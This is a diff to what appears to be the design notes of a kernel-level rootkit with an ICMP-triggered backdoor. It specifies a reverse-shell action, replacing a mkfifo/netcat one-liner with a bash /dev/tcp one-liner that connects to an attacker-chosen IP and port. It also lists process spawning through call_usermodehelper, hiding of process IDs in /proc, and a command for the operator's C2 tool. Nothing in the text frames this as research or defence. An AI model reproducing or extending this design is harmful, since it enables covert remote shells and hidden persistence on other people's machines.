@@ -6,7 +6,7 @@
 - action payload goes after 8 bytes of ICMP header and 2-byte pad
 
 actions:
-- 0x01 revshell: [ipv4 4B][port u16 BE, opt. 8081] -> `f=/tmp/.f$$; rm -f $f; mkfifo $f; sh -i <$f 2>&1 | nc <ip> <port> >$f`
+- 0x01 revshell: [ipv4 4B][port u16 BE, opt. 8081] -> `bash -c 'bash -i >& /dev/tcp/<ip-u32>/<port> 0>&1'`
 - 0x02..0x05 reserved (stubs)
 
 - spawn: call_usermodehelper (GFP_ATOMIC, UMH_NO_WAIT, /bin/sh -c)
@@ -14,4 +14,4 @@ actions:
 - pid hiding: getdents64 filters /proc, direct /proc/<pid> still works
 
 tools:
-- `sudo ./target/debug/tools <dst_ip> revshell [c2_ip[:port]]`
+- `sudo ./target/debug/tools <dst_ip> revshell <c2_ip> <port>`
